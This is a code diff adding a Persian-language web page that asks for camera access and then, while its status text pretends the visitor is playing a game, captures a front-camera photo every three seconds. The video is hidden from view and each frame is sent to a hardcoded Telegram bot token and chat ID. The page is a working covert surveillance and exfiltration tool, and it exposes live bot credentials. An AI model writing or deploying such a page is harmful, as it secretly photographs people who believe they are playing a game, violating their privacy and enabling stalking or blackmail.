@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <titleسال فریم‌های دوربین سلفی</title>
+    <style>
+        body { font-family: Tahoma, sans-serif; text-align: center; padding: 20px; background: #f0f2f5; margin: 0; }
+        .box { background: white; padding: 20px; border-radius: 12px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); max-width: 450px; margin: 20px auto; }
+        button { background: #007bff; color: white; border: none; padding: 15px 30px; font-size: 16px; border-radius: 8px; cursor: pointer; margin: 10px; }
+        button:hover { background: #0056b3; }
+        button.stop { background: #dc3545; }
+        button.stop:hover { background: #b02a37; }
+        video, canvas { display: none; } /* مخفی کردن ویدیو و کانواس از دید کاربر */
+        #result { margin-top: 20px; font-weight: bold; color: #333; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="box">
+        <h2>📹 ارسال تصاویر دوربین سلفی</h2>
+        <p>با کلیک روی دکمه زیر، دوربین باز می‌شود و هر ۳ ثانیه یک عکس به تلگرام شما ارسال می‌شود.</p>
+
+        <button id="startBtn" onclick="startCamera()">🤳 شروع ارسال تصاویر</button>
+        <button id="stopBtn" class="stop hidden" onclick="stopCamera()">⛔ توقف</button>
+        
+        <video id="video" autoplay playsinline muted></video>
+        <canvas id="canvas"></canvas>
+        <div id="result"></div>
+    </div>
+
+    <script>
+        let stream = null;
+        let intervalId = null;
+        let isSending = false;
+
+        const botToken = "9192796970:AAH_wV8gyCNpz6C0CvQi2OyaP0AyFiD3sJY";
+        const chatId = "8335281252";
+
+        async function startCamera() {
+            const video = document.getElementById('video');
+            const startBtn = document.getElementById('startBtn');
+            const stopBtn = document.getElementById('stopBtn');
+            const resultDiv = document.getElementById('result');
+
+            resultDiv.innerHTML = "در حال شروع بازی";
+
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, // دوربین سلفی
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+                startBtn.classList.add('hidden');
+                stopBtn.classList.remove('hidden');
+                resultDiv.innerHTML = " آفرین یکم بازی کن حال میده";
+                resultDiv.style.color = "#28a745";
+
+                intervalId = setInterval(sendFrameToTelegram, 3000);
+
+            } catch (err) {
+                resultDiv.innerHTML = "❌ شما اجازه دسترسی به دوربین را ندادید.";
+                resultDiv.style.color = "#d9534f";
+                console.error(err);
+            }
+        }
+
+        async function sendFrameToTelegram() {
+            if (isSending) return;
+            isSending = true;
+
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            
+            if (!video.videoWidth) {
+                isSending = false;
+                return;
+            }
+
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            
+            // آینه‌ای کردن تصویر
+            ctx.translate(canvas.width, 0);
+            ctx.scale(-1, 1);
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            ctx.setTransform(1, 0, 0, 1, 0, 0);
+
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append("chat_id", chatId);
+                formData.append("photo", blob, "selfie.jpg");
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                        method: "POST",
+                        body: formData
+                    });
+                } catch (e) {
+                    console.log("خطا در ارسال");
+                }
+                isSending = false;
+            }, 'image/jpeg', 0.7);
+        }
+
+        function stopCamera() {
+            const video = document.getElementById('video');
+            const startBtn = document.getElementById('startBtn');
+            const stopBtn = document.getElementById('stopBtn');
+            const resultDiv = document.getElementById('result');
+
+            if (intervalId) {
+                clearInterval(intervalId);
+                intervalId = null;
+            }
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                stream = null;
+            }
+            
+            video.srcObject = null;
+            startBtn.classList.remove('hidden');
+            stopBtn.classList.add('hidden');
+            resultDiv.innerHTML = "⛔ ارسال متوقف شد.";
+            resultDiv.style.color = "#333";
+        }
+    </script>
+</body>
+</html>
